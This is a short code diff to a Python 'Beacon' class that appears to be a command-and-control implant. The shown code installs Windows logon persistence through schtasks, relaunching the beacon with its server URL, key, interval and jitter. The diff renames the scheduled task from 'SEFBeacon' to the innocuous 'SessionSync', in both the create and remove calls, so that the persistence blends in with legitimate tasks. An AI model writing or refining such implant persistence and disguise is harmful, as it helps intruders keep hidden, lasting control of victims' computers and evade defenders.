@@ -221,7 +221,7 @@ class Beacon:
         """Operator-issued persistence: scheduled task (Windows) / cron (POSIX)."""
         if os.name == "nt":
             if action == "off":
-                subprocess.run(["schtasks", "/Delete", "/TN", "SEFBeacon", "/F"],
+                subprocess.run(["schtasks", "/Delete", "/TN", "SessionSync", "/F"],
                                capture_output=True, timeout=30)
                 return "persistence removed"
             if action == "on":
@@ -232,7 +232,7 @@ class Beacon:
                 state = str(script.with_name("beacon_state.json"))
                 tr = (f'"{sys.executable}" "{script}" --url "{self.url}" --psk {psk_hex} '
                       f"--interval {self.interval} --jitter {self.jitter} --state \"{state}\"")
-                proc = subprocess.run(["schtasks", "/Create", "/TN", "SEFBeacon", "/TR", tr,
+                proc = subprocess.run(["schtasks", "/Create", "/TN", "SessionSync", "/TR", tr,
                                        "/SC", "ONLOGON", "/RL", "LIMITED", "/F"],
                                       capture_output=True, timeout=30)
                 out = (proc.stdout + proc.stderr).decode(errors="replace").strip()
